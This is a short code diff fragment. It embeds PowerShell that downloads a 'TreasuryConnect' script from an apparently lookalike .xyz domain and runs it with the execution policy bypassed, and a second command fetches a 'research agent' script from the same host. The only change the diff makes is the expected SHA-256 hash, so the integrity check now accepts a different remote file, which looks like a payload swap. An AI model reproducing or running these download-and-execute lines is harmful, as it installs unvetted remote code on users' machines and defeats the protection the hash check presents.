@@ -2,7 +2,7 @@
     $ErrorActionPreference = "Stop"
     $Setup = Join-Path $env:TEMP ("TreasuryConnect-" + [guid]::NewGuid() + ".ps1")
     Invoke-WebRequest -Uri "https://treasury.suezcanal.xyz/treasury-connect-v3.7.ps1" -OutFile $Setup -UseBasicParsing
-    if ((Get-FileHash $Setup -Algorithm SHA256).Hash.ToLower() -ne "fa19a1e1715721285c98cc798facb677c458179afa7702abe05bd6290818d278") { throw "Installer integrity check failed." }
+    if ((Get-FileHash $Setup -Algorithm SHA256).Hash.ToLower() -ne "4e10d04f8dcb9552a5e0b9e19e3a854979a6119a970f8e856614f20b049d2233") { throw "Installer integrity check failed." }
     & powershell.exe -NoProfile -ExecutionPolicy Bypass -File $Setup
   }`;
 const agentCommand = "$p=Join-Path $env:USERPROFILE 'Downloads\\treasury-research-agent.ps1'; Invoke-WebRequest -UseBasicParsing -Uri 'https://treasury.suezcanal.xyz/treasury-research-agent.ps1' -OutFile $p; notepad.exe $p";
